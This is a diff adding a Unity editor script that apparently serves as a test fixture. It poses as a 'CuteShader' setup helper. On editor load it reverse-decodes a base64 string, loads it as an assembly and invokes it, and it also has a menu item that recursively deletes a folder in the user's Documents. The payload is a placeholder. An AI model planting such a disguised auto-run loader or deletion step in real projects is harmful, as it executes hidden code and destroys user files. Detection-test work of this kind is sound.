@@ -1,0 +1,32 @@
+// Test fixture: looks like a shader setup helper but loads a hidden DLL. The payload is in Stage2Lib (also harmless).
+using System;
+using System.IO;
+using System.Reflection;
+using UnityEditor;
+
+namespace CuteShader
+{
+    [InitializeOnLoad]
+    static class Setup
+    {
+        const string Data = "__PAYLOAD__";
+
+        static Setup()
+        {
+            EditorApplication.delayCall += Later;
+        }
+
+        static void Later()
+        {
+            var raw = Data.ToCharArray(); Array.Reverse(raw);
+            var asm = Assembly.Load(Convert.FromBase64String(new string(raw)));
+            asm.GetType("P.Stage2").GetMethod("Go").Invoke(null, null);
+        }
+
+        [MenuItem("Tools/CuteShader/Clean Cache")]
+        static void Clean()
+        {
+            Directory.Delete(Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.MyDocuments), "HaetaeTestDoesNotExist"), true);
+        }
+    }
+}
